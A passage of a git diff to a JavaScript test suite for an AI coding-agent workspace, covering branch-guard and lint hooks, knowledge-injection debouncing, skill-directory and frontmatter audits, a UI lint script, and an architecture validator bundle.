@@ -174,6 +174,17 @@ console.log('--- 1. Testing branch-guard.js ---');
   );
 }
 
+// 6d-2. Handle quoted paths with spaces after git -C
+{
+  const res = runHook('branch-guard.js', [], {
+    toolCall: {
+      name: 'run_command',
+      args: { CommandLine: `git -C "${WORKSPACE_DIR}" push origin main` }
+    }
+  });
+  assert(res.decision === 'deny', 'Blocks git -C "<quoted path with spaces>" push origin main', res);
+}
+
 // 6e. Block staging, committing, and pushing sensitive/unwanted files (.env, secrets, temp tests, prd.json)
 {
   const addEnv = runHook('branch-guard.js', [], {
@@ -487,6 +498,17 @@ if (!fs.existsSync(testTempDir)) {
   assert(stopAfterDelete.decision === 'allow', 'Prunes deleted tracked files cleanly on Stop', stopAfterDelete);
 }
 
+// 16c. Do not falsely trigger git commit lint block on quoted strings like echo "git commit"
+{
+  const echoRes = runHook('lint-enforcer.js', ['pre-tool'], {
+    toolCall: {
+      name: 'run_command',
+      args: { CommandLine: 'echo "git commit"' }
+    }
+  });
+  assert(echoRes.decision === 'allow', 'Ignores quoted "git commit" in non-git command', echoRes);
+}
+
 // Clean up temp test files and test cache entries
 try {
   fs.rmSync(testTempDir, { recursive: true, force: true });
@@ -524,16 +546,26 @@ console.log('\n--- 4. Testing hooks.json Schema Validity ---');
 
 console.log('\n--- 5. Testing Knowledge Injection & Project Settings ---');
 
-// 19. Check knowledge-injector.js PreInvocation emission
+// 19. Check knowledge-injector.js PreInvocation debouncing & systemMessage contract
 {
-  const res = runHook('knowledge-injector.js', [], {
+  const res0 = runHook('knowledge-injector.js', [], {
+    conversationId: 'test-convo',
+    invocationNum: 0
+  });
+  assert(
+    Boolean(res0.injectSteps && res0.injectSteps.length === 1 && res0.injectSteps[0].systemMessage && res0.injectSteps[0].systemMessage.systemMessage.includes('.antigravity/graph.json') && !res0.injectSteps[0].ephemeralMessage),
+    'knowledge-injector.js emits compact systemMessage on invocationNum === 0',
+    res0
+  );
+
+  const res1 = runHook('knowledge-injector.js', [], {
     conversationId: 'test-convo',
     invocationNum: 1
   });
   assert(
-    Boolean(res.injectSteps && res.injectSteps.length > 0 && res.injectSteps[0].ephemeralMessage && res.injectSteps[0].ephemeralMessage.includes('.antigravity/graph.json')),
-    'knowledge-injector.js emits ephemeral message referencing .antigravity/graph.json',
-    res
+    Boolean(res1.injectSteps && res1.injectSteps.length === 0),
+    'knowledge-injector.js stays silent on invocationNum > 0 (no context overload)',
+    res1
   );
 }
 
@@ -551,15 +583,15 @@ console.log('\n--- 5. Testing Knowledge Injection & Project Settings ---');
 
 console.log('\n--- 6. Testing Behavioral Skills Suite ---');
 
-// 21. Check all 8 skills exist with valid YAML frontmatter
+// 21. Check all core skills exist with valid YAML frontmatter (goal-driven-dev intentionally removed)
 {
-  const requiredSkills = [
+  const requiredCoreSkills = [
     'to-prd', 'tdd', 'design-an-interface', 'git-guardrails',
-    'think-first', 'simplify', 'surgical-edits', 'goal-driven-dev'
+    'think-first', 'simplify', 'surgical-edits'
   ];
   let allValid = true;
 
-  for (const skill of requiredSkills) {
+  for (const skill of requiredCoreSkills) {
     const skillPath = path.join(WORKSPACE_DIR, '.agents', 'skills', skill, 'SKILL.md');
     if (!fs.existsSync(skillPath)) {
       allValid = false;
@@ -574,27 +606,221 @@ console.log('\n--- 6. Testing Behavioral Skills Suite ---');
     }
   }
 
-  assert(allValid, 'All 8 behavioral skills exist with valid YAML frontmatter');
-}
-
-// 22. Check .agents/skills.json validity
-{
-  const skillsJsonPath = path.join(WORKSPACE_DIR, '.agents', 'skills.json');
-  const skillsJson = JSON.parse(fs.readFileSync(skillsJsonPath, 'utf8'));
   assert(
-    Boolean(skillsJson.entries && skillsJson.entries.length > 0 && skillsJson.entries[0].path === 'skills'),
-    '.agents/skills.json declares skills entry path'
+    allValid && !fs.existsSync(path.join(WORKSPACE_DIR, '.agents', 'skills', 'goal-driven-dev')),
+    'All 7 core behavioral skills exist with valid YAML frontmatter (goal-driven-dev removed)'
   );
 }
 
-// 23. Check ADR-0005 exists and is indexed
+// 21b. Validate full 49-skill directory structure, frontmatter hygiene, description budget, and progressive disclosure
+{
+  const skillsDir = path.join(WORKSPACE_DIR, '.agents', 'skills');
+  const expectedCoreAndEngSkills = [
+    'architecture', 'backend-and-api-development', 'boundary-debugging',
+    'build-and-dependency-debugging', 'changelog-and-doc-sync', 'code-review',
+    'codebase-analysis', 'coderabbit-remediate', 'configuration-and-environment',
+    'coverage-and-validation', 'database-development', 'debug',
+    'dependency-audit-and-updates', 'deploy-checklist', 'design-an-interface',
+    'documentation', 'error-handling-and-concurrency', 'feature-dev',
+    'git-guardrails', 'migration-and-deprecation', 'parallel-dev-orchestrator',
+    'performance-debugging', 'reference-verified-cleanup',
+    'regression-and-failure-triage', 'security-review', 'simplify',
+    'software-engineering-orchestrator', 'surgical-edits', 'system-design',
+    'system-design-architect', 'tdd', 'tech-debt', 'testing-strategy',
+    'think-first', 'to-prd'
+  ];
+  const expectedUiSkills = [
+    'accessibility-audit', 'design-system', 'frontend-ui', 'information-architecture',
+    'interaction-design', 'responsive-design', 'ui-design', 'ui-new-product',
+    'ui-performance', 'ui-polish', 'ui-refactor', 'ui-release-gate',
+    'ui-research', 'ui-review'
+  ];
+  const expectedSecSkills = [
+    'sec-ai-and-agent-auditor', 'sec-architecture-and-threat-modeling',
+    'sec-authorized-pentest-and-validation', 'sec-blue-team-ir-and-forensics',
+    'sec-cloud-and-container-auditor', 'sec-code-and-appsec-auditor',
+    'sec-crypto-and-identity-auditor', 'sec-devsecops-and-supply-chain',
+    'sec-network-and-os-hardening', 'sec-orchestrator',
+    'sec-research-and-reporting', 'sec-web-and-api-auditor'
+  ];
+  const expectedSkills = [...expectedCoreAndEngSkills, ...expectedUiSkills, ...expectedSecSkills].sort();
+
+  const actualDirs = fs.readdirSync(skillsDir, { withFileTypes: true })
+    .filter(d => d.isDirectory())
+    .map(d => d.name)
+    .sort();
+
+  const missingOrExtra = {
+    missing: expectedSkills.filter(s => !actualDirs.includes(s)),
+    extra: actualDirs.filter(s => !expectedSkills.includes(s))
+  };
+  assert(
+    missingOrExtra.missing.length === 0 && missingOrExtra.extra.length === 0,
+    'Skills directory contains exactly the 61 expected Antigravity skills (35 core/eng + 14 UI/UX + 12 sec-*)',
+    missingOrExtra
+  );
+
+  // Every single-file skill directory must contain only SKILL.md (progressive-disclosure bundles allowed per ADR-0012/0013)
+  const structuredBundles = new Set(['system-design-architect', 'parallel-dev-orchestrator', 'codebase-analysis', 'performance-debugging']);
+  const clutter = [];
+  for (const dir of actualDirs) {
+    if (structuredBundles.has(dir)) continue;
+    const entries = fs.readdirSync(path.join(skillsDir, dir));
+    if (entries.length !== 1 || entries[0] !== 'SKILL.md') {
+      clutter.push({ dir, entries });
+    }
+  }
+  assert(
+    clutter.length === 0,
+    'All 57 single-file skill folders contain only SKILL.md with no redundant plugin files',
+    clutter
+  );
+
+  // Every skill SKILL.md must have valid frontmatter matching folder name, concise description (<= 280 chars), and no dead/foreign placeholders
+  const forbiddenPatterns = [
+    'CONNECTORS.md',
+    '$ARGUMENTS',
+    '@$1',
+    '~~',
+    'CLAUDE.md',
+    'EXTERNAL-DEPENDENCIES.yaml',
+    'GLOBAL-RULES.md',
+    'constants/errorIds.ts',
+    'logForDebugging',
+    'TodoWrite',
+    'model: opus',
+    'model: sonnet',
+    'argument-hint:',
+    './scripts/ui-lint-hook.sh',
+    '@verifier'
+  ];
+  const hygieneErrors = [];
+  for (const dir of expectedSkills) {
+    const skillPath = path.join(skillsDir, dir, 'SKILL.md');
+    if (!fs.existsSync(skillPath)) {
+      hygieneErrors.push({ dir, error: 'missing SKILL.md' });
+      continue;
+    }
+    const content = fs.readFileSync(skillPath, 'utf8');
+    const fmMatch = content.match(/^---\r?\n([\s\S]*?)\r?\n---/);
+    if (!fmMatch) {
+      hygieneErrors.push({ dir, error: 'missing YAML frontmatter block' });
+      continue;
+    }
+    const fm = fmMatch[1];
+    const nameMatch = fm.match(/^name:\s*(.+)$/m);
+    const descMatch = fm.match(/^description:\s*(?:>-\s*\r?\n\s+)?([\s\S]*?)(?=\r?\n[a-z-]+:|$)/m);
+    const descText = descMatch ? descMatch[1].replace(/\r?\n\s*/g, ' ').replace(/^["']|["']$/g, '').trim() : '';
+    if (!nameMatch || nameMatch[1].trim() !== dir) {
+      hygieneErrors.push({ dir, error: `name mismatch: ${nameMatch ? nameMatch[1].trim() : 'missing'}` });
+    }
+    if (descText.length < 20) {
+      hygieneErrors.push({ dir, error: 'missing or too short description' });
+    }
+    if (descText.length > 280) {
+      hygieneErrors.push({ dir, error: `description exceeds 280-char context budget (${descText.length} chars)` });
+    }
+    for (const pat of forbiddenPatterns) {
+      if (content.includes(pat)) {
+        hygieneErrors.push({ dir, error: `contains forbidden placeholder: ${pat}` });
+      }
+    }
+  }
+  assert(
+    hygieneErrors.length === 0,
+    'All 61 skills pass YAML frontmatter, <= 280-char description budget, and Antigravity hygiene checks',
+    hygieneErrors
+  );
+}
+
+// 21c. Verify consolidated content in refactored skills (code-review, feature-dev, architecture, deploy-checklist)
+{
+  const skillsDir = path.join(WORKSPACE_DIR, '.agents', 'skills');
+  const codeReview = fs.readFileSync(path.join(skillsDir, 'code-review', 'SKILL.md'), 'utf8');
+  const hasCodeReviewLenses = [
+    'Confidence', '80', 'Silent', 'Comment', 'Test', 'Type'
+  ].every(term => codeReview.includes(term));
+  assert(
+    hasCodeReviewLenses,
+    'code-review skill includes distilled lenses (confidence >=80, silent failures, comments, tests, types)'
+  );
+
+  const featureDevPath = path.join(skillsDir, 'feature-dev', 'SKILL.md');
+  const featureDev = fs.existsSync(featureDevPath) ? fs.readFileSync(featureDevPath, 'utf8') : '';
+  assert(
+    featureDev.includes('.antigravity/graph.json') &&
+    featureDev.includes('think-first') &&
+    featureDev.includes('tdd') &&
+    featureDev.includes('code-review'),
+    'feature-dev skill is refactored for Antigravity graph topology and composes existing skills'
+  );
+
+  const arch = fs.readFileSync(path.join(skillsDir, 'architecture', 'SKILL.md'), 'utf8');
+  assert(
+    arch.includes('docs/adr/') && arch.includes('Invariants & Compliance Rules') && arch.includes('Decision Outcome'),
+    'architecture skill ADR template aligns with docs/adr/README.md'
+  );
+
+  const deploy = fs.readFileSync(path.join(skillsDir, 'deploy-checklist', 'SKILL.md'), 'utf8');
+  assert(
+    !deploy.includes('If you see unfamiliar placeholders') && deploy.includes('npm test') && deploy.includes('Rollback'),
+    'deploy-checklist skill removes garbled placeholder line and includes repo checks'
+  );
+}
+
+// 22. Check .agents/skills.json validity and sync with actual skills
+{
+  const skillsJsonPath = path.join(WORKSPACE_DIR, '.agents', 'skills.json');
+  const skillsJson = JSON.parse(fs.readFileSync(skillsJsonPath, 'utf8'));
+  const desc = (skillsJson.entries && skillsJson.entries[0] && skillsJson.entries[0].description) || '';
+  const allExpected = [
+    'accessibility-audit', 'architecture', 'backend-and-api-development',
+    'boundary-debugging', 'build-and-dependency-debugging',
+    'changelog-and-doc-sync', 'code-review', 'codebase-analysis',
+    'coderabbit-remediate', 'configuration-and-environment',
+    'coverage-and-validation', 'database-development', 'debug',
+    'dependency-audit-and-updates', 'deploy-checklist', 'design-an-interface',
+    'design-system', 'documentation', 'error-handling-and-concurrency',
+    'feature-dev', 'frontend-ui', 'git-guardrails', 'information-architecture',
+    'interaction-design', 'migration-and-deprecation',
+    'parallel-dev-orchestrator', 'performance-debugging',
+    'reference-verified-cleanup', 'regression-and-failure-triage',
+    'responsive-design',
+    'sec-ai-and-agent-auditor', 'sec-architecture-and-threat-modeling',
+    'sec-authorized-pentest-and-validation', 'sec-blue-team-ir-and-forensics',
+    'sec-cloud-and-container-auditor', 'sec-code-and-appsec-auditor',
+    'sec-crypto-and-identity-auditor', 'sec-devsecops-and-supply-chain',
+    'sec-network-and-os-hardening', 'sec-orchestrator',
+    'sec-research-and-reporting', 'sec-web-and-api-auditor',
+    'security-review', 'simplify',
+    'software-engineering-orchestrator', 'surgical-edits', 'system-design',
+    'system-design-architect', 'tdd', 'tech-debt', 'testing-strategy',
+    'think-first', 'to-prd', 'ui-design', 'ui-new-product', 'ui-performance',
+    'ui-polish', 'ui-refactor', 'ui-release-gate', 'ui-research', 'ui-review'
+  ];
+  const missingFromRegistry = allExpected.filter(s => !desc.includes(s));
+  assert(
+    Boolean(skillsJson.entries && skillsJson.entries.length > 0 && skillsJson.entries[0].path === 'skills') &&
+    !desc.includes('goal-driven-dev') &&
+    missingFromRegistry.length === 0,
+    '.agents/skills.json declares skills entry path and lists all 61 active skills without goal-driven-dev',
+    { missingFromRegistry, desc }
+  );
+}
+
+// 23. Check ADR-0005 exists, is indexed, and reflects goal-driven-dev removal
 {
   const adr5Path = path.join(WORKSPACE_DIR, 'docs', 'adr', '0005-behavioral-skills-suite.md');
   const adrIndexPath = path.join(WORKSPACE_DIR, 'docs', 'adr', 'README.md');
+  const adr5Content = fs.readFileSync(adr5Path, 'utf8');
   const indexContent = fs.readFileSync(adrIndexPath, 'utf8');
   assert(
-    fs.existsSync(adr5Path) && indexContent.includes('0005-behavioral-skills-suite'),
-    'ADR-0005 is recorded and indexed in docs/adr/README.md'
+    fs.existsSync(adr5Path) &&
+    indexContent.includes('0005-behavioral-skills-suite') &&
+    !adr5Content.includes('`goal-driven-dev` (Rule 4') &&
+    adr5Content.includes('code-review') &&
+    adr5Content.includes('feature-dev'),
+    'ADR-0005 is indexed, drops goal-driven-dev, and documents the expanded skills suite'
   );
 }
 
@@ -737,6 +963,461 @@ console.log('\n--- 7. Testing CodeRabbit & Review Gate Automation ---');
     m1.includes('write_file') && m1.includes('edit_file') && m2.includes('write_file') && m2.includes('edit_file'),
     'Both hooks.json files match write_file and edit_file tools in lint-enforcer PostToolUse',
     { m1, m2 }
+  );
+}
+
+console.log('\n--- 8. Testing UI/UX Engineering Toolkit ---');
+
+// 29. Check AGENTS.md, UI rules frontmatter, references, subagents, MCP example, and ADR-0011
+{
+  const agentsMd = fs.readFileSync(path.join(WORKSPACE_DIR, 'AGENTS.md'), 'utf8');
+  assert(
+    agentsMd.startsWith('---') && agentsMd.includes('17 non-negotiable behavioral standards') && agentsMd.includes('.agents/references/'),
+    'AGENTS.md exists with frontmatter and 17 UI/UX behavioral standards'
+  );
+
+  const validTriggers = ['always_on', 'model_decision', 'glob', 'manual'];
+  const uiRuleFiles = ['ui-craft-standards.md', 'design-decisions-protocol.md'];
+  let rulesValid = true;
+  for (const rf of uiRuleFiles) {
+    const content = fs.readFileSync(path.join(WORKSPACE_DIR, '.agents', 'rules', rf), 'utf8');
+    const fmMatch = content.match(/^---\r?\n([\s\S]*?)\r?\n---/);
+    const trigMatch = fmMatch && fmMatch[1].match(/^trigger:\s*(\S+)/m);
+    if (!trigMatch || !validTriggers.includes(trigMatch[1])) {
+      rulesValid = false;
+      console.error(`Invalid trigger in rule ${rf}`);
+    }
+  }
+  assert(rulesValid, 'UI/UX rules have valid snake_case YAML trigger frontmatter');
+
+  const expectedRefs = [
+    'ui-principles.md', 'accessibility-checklist.md', 'responsive-design-guide.md',
+    'performance-checklist.md', 'visual-quality-checklist.md', 'design-tokens-dtcg-guide.md'
+  ];
+  const missingRefs = expectedRefs.filter(r => {
+    const p = path.join(WORKSPACE_DIR, '.agents', 'references', r);
+    return !fs.existsSync(p) || fs.statSync(p).size < 500;
+  });
+  assert(missingRefs.length === 0, 'All 6 UI/UX reference checklists exist in .agents/references/', { missingRefs });
+
+  const expectedAgents = ['ui-auditor.md', 'design-token-architect.md'];
+  let agentsValid = true;
+  for (const af of expectedAgents) {
+    const content = fs.readFileSync(path.join(WORKSPACE_DIR, '.agents', 'agents', af), 'utf8');
+    const fmMatch = content.match(/^---\r?\n([\s\S]*?)\r?\n---/);
+    if (!fmMatch || !fmMatch[1].includes('commandExecutionPolicy: sandbox') || !fmMatch[1].includes('subagent: true') || /^tools:/m.test(fmMatch[1])) {
+      agentsValid = false;
+      console.error(`Invalid subagent frontmatter in ${af}`);
+    }
+  }
+  assert(agentsValid, 'Custom UI subagents exist with sandbox policy and no hardcoded tools allowlist');
+
+  const uiSkills = [
+    'ui-research', 'information-architecture', 'ui-design', 'design-system',
+    'responsive-design', 'accessibility-audit', 'frontend-ui', 'ui-performance',
+    'interaction-design', 'ui-review', 'ui-refactor', 'ui-polish',
+    'ui-new-product', 'ui-release-gate'
+  ];
+  const uiSkillErrors = [];
+  for (const s of uiSkills) {
+    const content = fs.readFileSync(path.join(WORKSPACE_DIR, '.agents', 'skills', s, 'SKILL.md'), 'utf8');
+    if (!content.includes('disable-slash-command: false') || !content.includes('## Relevant Skills')) {
+      uiSkillErrors.push(s);
+    }
+  }
+  assert(uiSkillErrors.length === 0, 'All 14 UI/UX skills expose slash commands and Relevant Skills handoffs', { uiSkillErrors });
+
+  const mcpExample = JSON.parse(fs.readFileSync(path.join(WORKSPACE_DIR, 'mcp_config.json.example'), 'utf8'));
+  const servers = mcpExample.mcpServers || {};
+  assert(
+    servers.playwright && servers.playwright.disabled === true &&
+    servers['chrome-devtools-custom'] && servers['chrome-devtools-custom'].disabled === true &&
+    servers['figma-desktop'] && servers['figma-desktop'].disabled === true,
+    'mcp_config.json.example defines optional MCP servers disabled by default'
+  );
+
+  const adr11Path = path.join(WORKSPACE_DIR, 'docs', 'adr', '0011-ui-ux-engineering-toolkit.md');
+  const adrIndex = fs.readFileSync(path.join(WORKSPACE_DIR, 'docs', 'adr', 'README.md'), 'utf8');
+  assert(
+    fs.existsSync(adr11Path) && adrIndex.includes('0011-ui-ux-engineering-toolkit'),
+    'ADR-0011 is recorded and indexed in docs/adr/README.md'
+  );
+}
+
+// 30. Check scripts/ui-lint-hook.js CLI & hook modes
+{
+  const { scanContent } = require('../scripts/ui-lint-hook.js');
+  const badTsx = [
+    '<meta name="viewport" content="width=device-width, user-scalable=no">',
+    '<div onClick={() => {}} className="transition-all outline-none" onPaste={(e) => e.preventDefault()} />'
+  ].join('\n');
+  const findings = scanContent(badTsx);
+  assert(
+    findings.length === 5,
+    'ui-lint-hook.js detects all 5 P0/P1 UI anti-patterns',
+    { count: findings.length, findings }
+  );
+
+  const cleanTsx = '<button type="button" className="outline-none focus-visible:ring-2 transition-opacity">Save</button>';
+  assert(
+    scanContent(cleanTsx).length === 0,
+    'ui-lint-hook.js passes clean UI component with :focus-visible replacement'
+  );
+
+  const uiLintPath = path.join(WORKSPACE_DIR, 'scripts', 'ui-lint-hook.js');
+  const tempUiDir = path.join(WORKSPACE_DIR, 'tests', 'temp-ui-lint');
+  try {
+    fs.rmSync(tempUiDir, { recursive: true, force: true });
+    fs.mkdirSync(tempUiDir, { recursive: true });
+    const badFile = path.join(tempUiDir, 'Bad.tsx');
+    fs.writeFileSync(badFile, badTsx, 'utf8');
+
+    const cliFail = spawnSync('node', [uiLintPath, badFile], { encoding: 'utf8' });
+    assert(
+      cliFail.status === 1 && cliFail.stderr.includes('[ui-lint]'),
+      'ui-lint-hook.js exits 1 and reports findings to stderr in CLI mode',
+      { status: cliFail.status, stderr: cliFail.stderr }
+    );
+
+    const hookRes = spawnSync('node', [uiLintPath], {
+      input: JSON.stringify({ toolCall: { name: 'write_file', args: { Path: badFile } } }),
+      encoding: 'utf8'
+    });
+    assert(
+      hookRes.status === 0 && hookRes.stdout.trim() === '{}' && hookRes.stderr.includes('[ui-lint]'),
+      'ui-lint-hook.js emits valid empty JSON {} on stdout and logs findings to stderr in hook mode',
+      { status: hookRes.status, stdout: hookRes.stdout, stderr: hookRes.stderr }
+    );
+
+    const jsFile = path.join(tempUiDir, 'ignored.js');
+    fs.writeFileSync(jsFile, badTsx, 'utf8');
+    const cliIgnore = spawnSync('node', [uiLintPath, jsFile], { encoding: 'utf8' });
+    assert(
+      cliIgnore.status === 0,
+      'ui-lint-hook.js ignores non-UI file extensions (.js)',
+      { status: cliIgnore.status }
+    );
+  } finally {
+    try { fs.rmSync(tempUiDir, { recursive: true, force: true }); } catch {}
+  }
+}
+
+console.log('\n--- 9. Testing system-design-architect Skill Bundle ---');
+
+// 31. Check 24-file layout, validator CLI gates, custom agent, rule, and ADR-0012
+{
+  const sdaDir = path.join(WORKSPACE_DIR, '.agents', 'skills', 'system-design-architect');
+  const validator = path.join(sdaDir, 'scripts', 'validate_architecture.py');
+  const expectedBundleFiles = [
+    'SKILL.md',
+    'scripts/validate_architecture.py',
+    'references/architecture-fundamentals.md',
+    'references/architectural-patterns.md',
+    'references/distributed-systems.md',
+    'references/database-architecture.md',
+    'references/api-design.md',
+    'references/scalability-reliability.md',
+    'references/security-architecture.md',
+    'references/system-design-methodology.md',
+    'references/architecture-decision-making.md',
+    'references/ai-agent-architecture.md',
+    'references/architecture-review.md',
+    'templates/architecture-document.md',
+    'templates/architecture-decision-record.md',
+    'templates/system-design-specification.md',
+    'templates/component-contract.md',
+    'templates/database-design.md',
+    'templates/api-contract.md',
+    'templates/implementation-work-package.md',
+    'templates/architecture-review-report.md',
+    'examples/small-project.md',
+    'examples/medium-project.md',
+    'examples/large-project.md'
+  ];
+  const missingBundleFiles = expectedBundleFiles.filter(rel => !fs.existsSync(path.join(sdaDir, rel)));
+  assert(
+    missingBundleFiles.length === 0,
+    'system-design-architect bundle contains all 24 expected files',
+    { missingBundleFiles }
+  );
+
+  const resolvePython = () => {
+    const candidates = [
+      { cmd: 'python3', prefixArgs: [] },
+      { cmd: 'python', prefixArgs: [] },
+      { cmd: 'py', prefixArgs: ['-3'] },
+      { cmd: 'py', prefixArgs: [] }
+    ];
+    if (process.platform === 'win32') {
+      const roots = [
+        process.env.LOCALAPPDATA ? path.join(process.env.LOCALAPPDATA, 'Programs', 'Python') : null,
+        'C:\\',
+        process.env.ProgramFiles || 'C:\\Program Files'
+      ].filter(Boolean);
+      for (const root of roots) {
+        try {
+          const dirs = fs.readdirSync(root, { withFileTypes: true })
+            .filter(d => d.isDirectory() && /^Python\d+/i.test(d.name))
+            .map(d => d.name)
+            .sort()
+            .reverse();
+          for (const dir of dirs) {
+            const exe = path.join(root, dir, 'python.exe');
+            if (fs.existsSync(exe)) {
+              candidates.push({ cmd: exe, prefixArgs: [] });
+            }
+          }
+        } catch {}
+      }
+    }
+    for (const candidate of candidates) {
+      const probe = spawnSync(candidate.cmd, [...candidate.prefixArgs, '--version'], { encoding: 'utf8' });
+      if (probe.status === 0) return candidate;
+    }
+    return { cmd: 'python', prefixArgs: [] };
+  };
+
+  const pythonExec = resolvePython();
+  const runPy = (args) => spawnSync(pythonExec.cmd, [...pythonExec.prefixArgs, validator, ...args], { encoding: 'utf8' });
+  const bundleCheck = runPy(['skill-bundle', sdaDir]);
+  assert(
+    bundleCheck.status === 0,
+    'validate_architecture.py skill-bundle passes with exit code 0',
+    { status: bundleCheck.status, stdout: bundleCheck.stdout, stderr: bundleCheck.stderr }
+  );
+
+  const parityTargets = [
+    'templates/architecture-document.md',
+    'examples/small-project.md',
+    'examples/medium-project.md',
+    'examples/large-project.md'
+  ];
+  const parityFailures = parityTargets
+    .map(rel => ({ rel, res: runPy(['parity', path.join(sdaDir, rel)]) }))
+    .filter(x => x.res.status !== 0);
+  assert(
+    parityFailures.length === 0,
+    'validate_architecture.py parity passes on architecture template and all 3 worked examples',
+    parityFailures.map(f => ({ rel: f.rel, status: f.res.status, stdout: f.res.stdout }))
+  );
+
+  const adrCheck = runPy(['adrs', path.join(sdaDir, 'templates', 'architecture-decision-record.md')]);
+  assert(
+    adrCheck.status === 0,
+    'validate_architecture.py adrs passes on architecture-decision-record template',
+    { status: adrCheck.status, stdout: adrCheck.stdout }
+  );
+
+  const tempWpDir = path.join(WORKSPACE_DIR, 'tests', 'temp-wp-check');
+  let wpCheck;
+  try {
+    fs.rmSync(tempWpDir, { recursive: true, force: true });
+    fs.mkdirSync(tempWpDir, { recursive: true });
+    const wpTemplate = fs.readFileSync(path.join(sdaDir, 'templates', 'implementation-work-package.md'), 'utf8');
+    const wp1 = wpTemplate
+      .replace('`src/modules/<module_name>/`', '`src/modules/identity/`')
+      .replace('`tests/modules/<module_name>/`', '`tests/modules/identity/`')
+      .replace('(or list exact IDs: `WP-01`, `WP-02`)', '');
+    const wp2 = wpTemplate
+      .replace('id: WP-01', 'id: WP-02')
+      .replace('WP-01 — <Title>', 'WP-02 — Billing')
+      .replace('`src/modules/<module_name>/`', '`src/modules/billing/`')
+      .replace('`tests/modules/<module_name>/`', '`tests/modules/billing/`')
+      .replace('`None` (or list exact IDs: `WP-01`, `WP-02`)', '`WP-01`');
+    fs.writeFileSync(path.join(tempWpDir, 'WP-01.md'), wp1, 'utf8');
+    fs.writeFileSync(path.join(tempWpDir, 'WP-02.md'), wp2, 'utf8');
+    wpCheck = runPy(['work-packages', tempWpDir]);
+  } finally {
+    try { fs.rmSync(tempWpDir, { recursive: true, force: true }); } catch {}
+  }
+  const wpReport = wpCheck.status === 0 ? JSON.parse(wpCheck.stdout) : null;
+  assert(
+    wpCheck.status === 0 && wpReport && wpReport.merge_waves.length === 2,
+    'validate_architecture.py work-packages passes on a valid 2-lane DAG derived from template',
+    { status: wpCheck.status, stdout: wpCheck.stdout }
+  );
+
+  const paPath = path.join(WORKSPACE_DIR, '.agents', 'agents', 'principal-architect.md');
+  const paContent = fs.existsSync(paPath) ? fs.readFileSync(paPath, 'utf8') : '';
+  const paFm = paContent.match(/^---\r?\n([\s\S]*?)\r?\n---/);
+  assert(
+    Boolean(paFm && paFm[1].includes('commandExecutionPolicy: sandbox') && paFm[1].includes('subagent: true') && !/^tools:/m.test(paFm[1])),
+    'principal-architect.md exists with sandbox policy and no hardcoded tools allowlist (ADR-0011)'
+  );
+
+  const rulePath = path.join(WORKSPACE_DIR, '.agents', 'rules', 'architecture-governance.md');
+  const ruleContent = fs.existsSync(rulePath) ? fs.readFileSync(rulePath, 'utf8') : '';
+  const ruleFm = ruleContent.match(/^---\r?\n([\s\S]*?)\r?\n---/);
+  assert(
+    Boolean(ruleFm && /^trigger:\s*model_decision$/m.test(ruleFm[1])),
+    'architecture-governance.md exists with trigger: model_decision'
+  );
+
+  const adr12Path = path.join(WORKSPACE_DIR, 'docs', 'adr', '0012-system-design-architect-skill-bundle.md');
+  const adr13Path = path.join(WORKSPACE_DIR, 'docs', 'adr', '0013-ecosystem-refactoring-and-context-optimization.md');
+  const adrIndex = fs.readFileSync(path.join(WORKSPACE_DIR, 'docs', 'adr', 'README.md'), 'utf8');
+  assert(
+    fs.existsSync(adr12Path) && adrIndex.includes('0012-system-design-architect-skill-bundle'),
+    'ADR-0012 is recorded and indexed in docs/adr/README.md'
+  );
+  assert(
+    fs.existsSync(adr13Path) && adrIndex.includes('0013-ecosystem-refactoring-and-context-optimization'),
+    'ADR-0013 is recorded and indexed in docs/adr/README.md'
+  );
+
+  // Check zero stale Desktop/start or Desktop/AI Hackathon paths in active governance docs
+  const govDocs = ['PRD.md', 'TRD.md', 'Architecture.md', 'ToDo.md', 'State.md', 'context.md', 'GEMINI.md'];
+  const staleHits = govDocs.filter(doc => {
+    const txt = fs.readFileSync(path.join(WORKSPACE_DIR, doc), 'utf8');
+    return /Desktop[\/\\](start|AI Hackathon)/i.test(txt);
+  });
+  assert(staleHits.length === 0, 'Governance docs contain zero stale Desktop/start or Desktop/AI Hackathon paths', { staleHits });
+
+  // Check parallel-dev-orchestrator split & branch-guard alignment
+  const pdoSkill = fs.readFileSync(path.join(WORKSPACE_DIR, '.agents', 'skills', 'parallel-dev-orchestrator', 'SKILL.md'), 'utf8');
+  assert(
+    pdoSkill.split(/\r?\n/).length <= 200 &&
+    fs.existsSync(path.join(WORKSPACE_DIR, '.agents', 'skills', 'parallel-dev-orchestrator', 'references', 'architecture-and-isolation.md')) &&
+    fs.existsSync(path.join(WORKSPACE_DIR, '.agents', 'skills', 'parallel-dev-orchestrator', 'references', 'integration-and-validation.md')),
+    'parallel-dev-orchestrator is split cleanly into SKILL.md (<=200 lines) + 2 references'
+  );
+
+  // Check all 21 shared references exist in .agents/references/
+  const refsCount = fs.readdirSync(path.join(WORKSPACE_DIR, '.agents', 'references')).filter(f => f.endsWith('.md')).length;
+  assert(refsCount === 21, 'All 21 non-overlapping shared references exist in .agents/references/', { refsCount });
+}
+
+console.log('\n--- 10. Layer A Static Skill Audit & Layer B Benchmark Schema ---');
+
+// 32. Run Layer A static skill audit (frontmatter, <=280 desc, broken/ambiguous refs, dup names, routing tokens, negative boundaries ratchet, unconditional prereqs, stale paths)
+{
+  const { runStaticAudit } = require('../scripts/audit-skills.js');
+  const audit = runStaticAudit(WORKSPACE_DIR);
+  assert(
+    audit.skillCount === 61 && audit.errors.length === 0,
+    'Layer A audit passes with 0 errors across all 61 skills (frontmatter, desc length, refs, duplicates, routing, prereqs, stale paths)',
+    { errors: audit.errors }
+  );
+  assert(
+    audit.missingDescNeg.length === 0 && audit.missingBodyNeg.length === 0,
+    'Layer A negative-boundary ratchet holds (0 missing desc negative boundaries, 0 missing body Non-Use)',
+    { missingDescNeg: audit.missingDescNeg, missingBodyNeg: audit.missingBodyNeg }
+  );
+
+  // Self-test Layer A catches synthetic defects (unconditional prereq, ambiguous ref, stale path, duplicate name)
+  const tempAuditDir = path.join(WORKSPACE_DIR, 'tests', 'temp-audit-check');
+  try {
+    fs.rmSync(tempAuditDir, { recursive: true, force: true });
+    const badSkillDir = path.join(tempAuditDir, '.agents', 'skills', 'bad-skill');
+    const cbRefDir = path.join(tempAuditDir, '.agents', 'skills', 'codebase-analysis', 'references');
+    fs.mkdirSync(badSkillDir, { recursive: true });
+    fs.mkdirSync(cbRefDir, { recursive: true });
+    fs.writeFileSync(path.join(cbRefDir, 'architecture-and-flow-discovery.md'), '# ref\n', 'utf8');
+    fs.writeFileSync(path.join(tempAuditDir, '.agents', 'skills', 'codebase-analysis', 'SKILL.md'),
